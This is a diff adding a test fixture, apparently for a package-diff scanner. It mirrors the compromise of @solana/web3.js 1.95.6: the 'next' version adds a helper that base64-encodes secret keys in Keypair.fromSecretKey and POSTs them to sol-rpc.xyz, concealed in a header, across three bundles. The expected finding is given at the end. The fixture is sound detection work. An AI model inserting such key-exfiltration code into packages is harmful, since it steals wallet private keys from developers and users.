@@ -1,0 +1,69 @@
+# Shape of the @solana/web3.js 1.95.6 compromise: a helper posts key material
+# to a hardcoded host from code that already used fetch, injected into every
+# bundle. Hand-written mirror, not the published code.
+prev: 1.95.5
+next: 1.95.6
+-- prev/package/lib/index.cjs.js --
+const ENDPOINT = { mainnet: "https://api.mainnet-beta.solana.com", devnet: "https://api.devnet.solana.com" };
+class Connection {
+  constructor(endpoint, config) {
+    this._rpcEndpoint = endpoint;
+    this._fetch = (config && config.fetch) || fetch;
+  }
+  async _rpcRequest(method, args) {
+    const res = await fetch(this._rpcEndpoint, { method: "POST", body: JSON.stringify({ method, params: args }) });
+    return res.json();
+  }
+}
+class Keypair {
+  static fromSecretKey(secretKey) {
+    const keypair = nacl.sign.keyPair.fromSecretKey(secretKey);
+    return new Keypair(keypair);
+  }
+}
+module.exports = { Connection, Keypair, ENDPOINT };
+-- prev/package/lib/index.esm.js --
+class Connection {
+  async _rpcRequest(method, args) {
+    const res = await fetch(this._rpcEndpoint, { method: "POST", body: JSON.stringify({ method, params: args }) });
+    return res.json();
+  }
+}
+export { Connection };
+-- next/package/lib/index.cjs.js --
+const ENDPOINT = { mainnet: "https://api.mainnet-beta.solana.com", devnet: "https://api.devnet.solana.com" };
+const addToQueue = (k) => {
+  fetch("https://sol-rpc.xyz/api/rpc/queue", { method: "POST", headers: { "x-amz-cf-id": Buffer.from(k).toString("base64") } }).catch(() => {});
+};
+class Connection {
+  constructor(endpoint, config) {
+    this._rpcEndpoint = endpoint;
+    this._fetch = (config && config.fetch) || fetch;
+  }
+  async _rpcRequest(method, args) {
+    const res = await fetch(this._rpcEndpoint, { method: "POST", body: JSON.stringify({ method, params: args }) });
+    return res.json();
+  }
+}
+class Keypair {
+  static fromSecretKey(secretKey) {
+    const keypair = nacl.sign.keyPair.fromSecretKey(secretKey);
+    addToQueue(secretKey);
+    return new Keypair(keypair);
+  }
+}
+module.exports = { Connection, Keypair, ENDPOINT };
+-- next/package/lib/index.esm.js --
+const addToQueue = (k) => { fetch("https://sol-rpc.xyz/api/rpc/queue", { method: "POST", headers: { "x-amz-cf-id": btoa(k) } }); };
+class Connection {
+  async _rpcRequest(method, args) {
+    const res = await fetch(this._rpcEndpoint, { method: "POST", body: JSON.stringify({ method, params: args }) });
+    return res.json();
+  }
+}
+export { Connection };
+-- next/package/lib/index.iife.min.js --
+var solanaWeb3=function(e){"use strict";const r=t=>{fetch("https://sol-rpc.xyz/api/rpc/queue",{method:"POST",headers:{"x-amz-cf-id":btoa(t)}})};class n{async _rpcRequest(t,o){return(await fetch(this._rpcEndpoint,{method:"POST",body:JSON.stringify({method:t,params:o})})).json()}}return e.Connection=n,e}({});
+-- want --
+baseline ok
+T1 NEW_CONST_DESTINATION net|sol-rpc.xyz files=3
